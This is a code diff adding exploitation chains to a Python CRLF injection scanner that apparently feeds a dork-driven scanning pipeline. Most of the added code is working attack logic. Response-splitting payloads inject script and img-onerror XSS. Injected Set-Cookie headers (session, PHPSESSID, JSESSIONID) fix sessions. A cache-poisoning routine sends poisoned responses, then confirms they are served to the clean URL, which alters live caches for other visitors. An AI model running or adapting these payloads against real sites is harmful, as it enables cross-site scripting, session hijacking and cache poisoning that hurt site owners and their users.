@@ -1,5 +1,5 @@
 """
-CRLF Injection Scanner v2.0
+CRLF Injection Scanner v2.0 — Exploitation Depth Parity
 
 Detects:
 1. HTTP header injection via CRLF (%0d%0a)
@@ -11,6 +11,10 @@ Detects:
 7. POST body CRLF injection
 8. Location header reflection
 9. WAF-specific bypass payloads
+10. v2.0: XSS-via-CRLF chain (script injection via header split)
+11. v2.0: Session fixation (Set-Cookie session=attacker)
+12. v2.0: Cache poisoning PoC (X-Cache / Age header analysis)
+13. v2.0: Severity classification
 
 Integrates with: main_v3 pipeline
 """
@@ -37,6 +41,9 @@ class CRLFResult:
     injected_header: str = ""    # The header that was injected
     confidence: float = 0.0
     severity: str = "high"
+    xss_confirmed: bool = False
+    session_fixation: bool = False
+    cache_poisoned: bool = False
 
 
 # ──────────────────────────────────────────────────────────────
@@ -162,6 +169,26 @@ class CRLFScanner:
         # Header-based CRLF (Referer, X-Forwarded-For, Cookie)
         hdr_results = await self._test_header_crlf(url, session)
         results.extend(hdr_results)
+
+        # v2.0: Exploitation chains on confirmed CRLF results
+        if results:
+            first_hit = results[0]
+            # XSS-via-CRLF chain
+            xss_result = await self.verify_xss_via_crlf(url, session, first_hit)
+            if xss_result:
+                results.append(xss_result)
+            # Session fixation chain
+            fixation_result = await self.verify_session_fixation(url, session, first_hit)
+            if fixation_result:
+                results.append(fixation_result)
+            # Cache poisoning chain
+            cache_result = await self.verify_cache_poisoning(url, session, first_hit)
+            if cache_result:
+                results.append(cache_result)
+
+        # v2.0: Classify severity on all results
+        for r in results:
+            r.severity = self.classify_severity(r)
 
         if results:
             logger.info(f"[CRLF] Found {len(results)} CRLF issues on {url[:60]}")
@@ -442,3 +469,272 @@ class CRLFScanner:
             parsed.scheme, parsed.netloc, parsed.path,
             parsed.params, new_query, parsed.fragment,
         ))
+
+    # ═══════════════════════════════════════════════════════════════
+    #   v2.0: XSS-VIA-CRLF CHAIN
+    # ═══════════════════════════════════════════════════════════════
+
+    async def verify_xss_via_crlf(
+        self, url: str, session: aiohttp.ClientSession,
+        base_result: 'CRLFResult',
+    ) -> Optional['CRLFResult']:
+        """Escalate confirmed CRLF to XSS by injecting <script> tag via header split.
+
+        Takes a confirmed CRLF result and attempts to inject a full HTML body
+        with JavaScript via response splitting.
+        """
+        _XSS_MARKER = "MdXssProof7x9q"
+        xss_payloads = [
+            # Inject Content-Type + script body via CRLF
+            f"%0d%0aContent-Type:%20text/html%0d%0a%0d%0a<script>document.write('{_XSS_MARKER}')</script>",
+            f"%0aContent-Type:%20text/html%0a%0a<script>document.write('{_XSS_MARKER}')</script>",
+            # Inject directly into existing HTML body
+            f"%0d%0a%0d%0a<img%20src=x%20onerror=document.title='{_XSS_MARKER}'>",
+            # Double-encoded variant
+            f"%250d%250aContent-Type:%20text/html%250d%250a%250d%250a<script>document.write('{_XSS_MARKER}')</script>",
+        ]
+
+        parsed = urlparse(url)
+        params = parse_qs(parsed.query, keep_blank_values=True)
+        param = base_result.parameter
+        if param.startswith("["):
+            param = None  # path/header injection, use path
+
+        for xss_payload in xss_payloads:
+            async with self._semaphore:
+                try:
+                    if param and params:
+                        test_url = self._inject_param(url, param, params, f"test{xss_payload}")
+                    else:
+                        crlf_path = parsed.path.rstrip('/') + '/' + f"test{xss_payload}"
+                        test_url = urlunparse((
+                            parsed.scheme, parsed.netloc, crlf_path,
+                            '', parsed.query, '',
+                        ))
+
+                    async with session.get(
+                        test_url, ssl=False,
+                        timeout=aiohttp.ClientTimeout(total=self.timeout),
+                        allow_redirects=False,
+                    ) as resp:
+                        body = await self._safe_read_body(resp)
+                        if _XSS_MARKER in body:
+                            return CRLFResult(
+                                url=url, parameter=base_result.parameter,
+                                vulnerable=True,
+                                crlf_type="xss_via_crlf",
+                                payload_used=xss_payload[:120],
+                                evidence=f"XSS confirmed: {_XSS_MARKER} rendered in response body",
+                                injected_header="Content-Type: text/html + <script>",
+                                confidence=0.95, severity="critical",
+                                xss_confirmed=True,
+                            )
+                        # Also check if script tag appears in response even without marker execution
+                        if "<script>" in body and _XSS_MARKER in body:
+                            return CRLFResult(
+                                url=url, parameter=base_result.parameter,
+                                vulnerable=True,
+                                crlf_type="xss_via_crlf",
+                                payload_used=xss_payload[:120],
+                                evidence="Script tag injected via CRLF response splitting",
+                                injected_header="<script> via CRLF",
+                                confidence=0.90, severity="critical",
+                                xss_confirmed=True,
+                            )
+                except Exception as e:
+                    logger.debug(f"[CRLF] XSS chain error: {e}")
+
+        return None
+
+    # ═══════════════════════════════════════════════════════════════
+    #   v2.0: SESSION FIXATION VIA CRLF
+    # ═══════════════════════════════════════════════════════════════
+
+    async def verify_session_fixation(
+        self, url: str, session: aiohttp.ClientSession,
+        base_result: 'CRLFResult',
+    ) -> Optional['CRLFResult']:
+        """Attempt session fixation via CRLF Set-Cookie injection.
+
+        Injects a Set-Cookie header with a known session value and
+        verifies the cookie is actually set in the response.
+        """
+        _FIXATION_VALUE = "madydork_fixated_session_7x9q"
+        fixation_payloads = [
+            (f"%0d%0aSet-Cookie:%20session={_FIXATION_VALUE};%20Path=/;%20HttpOnly", "crlf"),
+            (f"%0aSet-Cookie:%20session={_FIXATION_VALUE};%20Path=/;%20HttpOnly", "lf"),
+            (f"%0d%0aSet-Cookie:%20PHPSESSID={_FIXATION_VALUE};%20Path=/", "php_crlf"),
+            (f"%0d%0aSet-Cookie:%20JSESSIONID={_FIXATION_VALUE};%20Path=/", "java_crlf"),
+            (f"%250d%250aSet-Cookie:%20session={_FIXATION_VALUE};%20Path=/", "dbl_crlf"),
+        ]
+
+        parsed = urlparse(url)
+        params = parse_qs(parsed.query, keep_blank_values=True)
+        param = base_result.parameter
+        if param.startswith("["):
+            param = None
+
+        for payload, enc_type in fixation_payloads:
+            async with self._semaphore:
+                try:
+                    if param and params:
+                        test_url = self._inject_param(url, param, params, f"test{payload}")
+                    else:
+                        crlf_path = parsed.path.rstrip('/') + '/' + f"test{payload}"
+                        test_url = urlunparse((
+                            parsed.scheme, parsed.netloc, crlf_path,
+                            '', parsed.query, '',
+                        ))
+
+                    async with session.get(
+                        test_url, ssl=False,
+                        timeout=aiohttp.ClientTimeout(total=self.timeout),
+                        allow_redirects=False,
+                    ) as resp:
+                        for sc in resp.headers.getall("Set-Cookie", []):
+                            if _FIXATION_VALUE in sc:
+                                return CRLFResult(
+                                    url=url, parameter=base_result.parameter,
+                                    vulnerable=True,
+                                    crlf_type="session_fixation",
+                                    payload_used=payload[:120],
+                                    evidence=f"Session fixation confirmed: Set-Cookie: {sc[:100]}",
+                                    injected_header=f"Set-Cookie: session={_FIXATION_VALUE}",
+                                    confidence=0.95, severity="critical",
+                                    session_fixation=True,
+                                )
+                except Exception as e:
+                    logger.debug(f"[CRLF] Session fixation test error: {e}")
+
+        return None
+
+    # ═══════════════════════════════════════════════════════════════
+    #   v2.0: CACHE POISONING PoC
+    # ═══════════════════════════════════════════════════════════════
+
+    async def verify_cache_poisoning(
+        self, url: str, session: aiohttp.ClientSession,
+        base_result: 'CRLFResult',
+    ) -> Optional['CRLFResult']:
+        """Test if CRLF injection can poison the HTTP cache.
+
+        Checks for caching headers (X-Cache, Age, Cache-Control) and
+        attempts to inject a poisoned response that would be cached.
+        """
+        _POISON_MARKER = "MdCachePoison7x9q"
+
+        # Step 1: Check if URL is cacheable
+        async with self._semaphore:
+            try:
+                async with session.get(
+                    url, ssl=False,
+                    timeout=aiohttp.ClientTimeout(total=self.timeout),
+                    allow_redirects=False,
+                ) as resp:
+                    cache_control = resp.headers.get("Cache-Control", "")
+                    x_cache = resp.headers.get("X-Cache", "")
+                    age = resp.headers.get("Age", "")
+                    cdn_cache = resp.headers.get("CF-Cache-Status", "") or \
+                                resp.headers.get("X-CDN-Cache", "") or \
+                                resp.headers.get("X-Varnish", "")
+
+                    is_cacheable = (
+                        "HIT" in x_cache.upper() or
+                        "HIT" in cdn_cache.upper() or
+                        age.isdigit() or
+                        ("public" in cache_control.lower() and "no-store" not in cache_control.lower())
+                    )
+
+                    if not is_cacheable:
+                        return None
+            except Exception:
+                return None
+
+        # Step 2: Attempt CRLF injection with poisoned response
+        poison_payloads = [
+            f"%0d%0aX-Poisoned:%20{_POISON_MARKER}",
+            f"%0aX-Poisoned:%20{_POISON_MARKER}",
+            f"%0d%0aContent-Type:%20text/html%0d%0a%0d%0a<poison>{_POISON_MARKER}</poison>",
+        ]
+
+        parsed = urlparse(url)
+        params = parse_qs(parsed.query, keep_blank_values=True)
+        param = base_result.parameter
+        if param.startswith("["):
+            param = None
+
+        for poison_payload in poison_payloads:
+            async with self._semaphore:
+                try:
+                    if param and params:
+                        test_url = self._inject_param(url, param, params, f"test{poison_payload}")
+                    else:
+                        crlf_path = parsed.path.rstrip('/') + '/' + f"test{poison_payload}"
+                        test_url = urlunparse((
+                            parsed.scheme, parsed.netloc, crlf_path,
+                            '', parsed.query, '',
+                        ))
+
+                    # Send the poisoning request
+                    async with session.get(
+                        test_url, ssl=False,
+                        timeout=aiohttp.ClientTimeout(total=self.timeout),
+                        allow_redirects=False,
+                    ) as resp:
+                        poison_header = resp.headers.get("X-Poisoned", "")
+                        body = await self._safe_read_body(resp)
+
+                        injected = _POISON_MARKER in poison_header or \
+                                   f"<poison>{_POISON_MARKER}</poison>" in body
+
+                        if not injected:
+                            continue
+
+                    # Step 3: Re-request the CLEAN URL and see if poisoned response is cached
+                    await asyncio.sleep(0.5)
+                    async with session.get(
+                        url, ssl=False,
+                        timeout=aiohttp.ClientTimeout(total=self.timeout),
+                        allow_redirects=False,
+                    ) as resp2:
+                        poison_header2 = resp2.headers.get("X-Poisoned", "")
+                        body2 = await self._safe_read_body(resp2)
+
+                        if _POISON_MARKER in poison_header2 or \
+                           f"<poison>{_POISON_MARKER}</poison>" in body2:
+                            return CRLFResult(
+                                url=url, parameter=base_result.parameter,
+                                vulnerable=True,
+                                crlf_type="cache_poisoning",
+                                payload_used=poison_payload[:120],
+                                evidence="Cache poisoning confirmed: poisoned response served to clean URL",
+                                injected_header=f"X-Poisoned: {_POISON_MARKER}",
+                                confidence=0.95, severity="critical",
+                                cache_poisoned=True,
+                            )
+                except Exception as e:
+                    logger.debug(f"[CRLF] Cache poisoning test error: {e}")
+
+        return None
+
+    # ═══════════════════════════════════════════════════════════════
+    #   v2.0: SEVERITY CLASSIFICATION
+    # ═══════════════════════════════════════════════════════════════
+
+    @staticmethod
+    def classify_severity(result: 'CRLFResult') -> str:
+        """Classify CRLF severity based on impact chain."""
+        if result.xss_confirmed or result.cache_poisoned:
+            return "critical"
+        if result.session_fixation:
+            return "critical"
+        ctype = result.crlf_type.lower()
+        if "response_split" in ctype or "response_queue_poison" in ctype:
+            return "critical"
+        if "cookie_inject" in ctype or "location_inject" in ctype:
+            return "high"
+        if "header_inject" in ctype:
+            return "high"
+        if "header_reflect" in ctype:
+            return "medium"
+        return "medium"
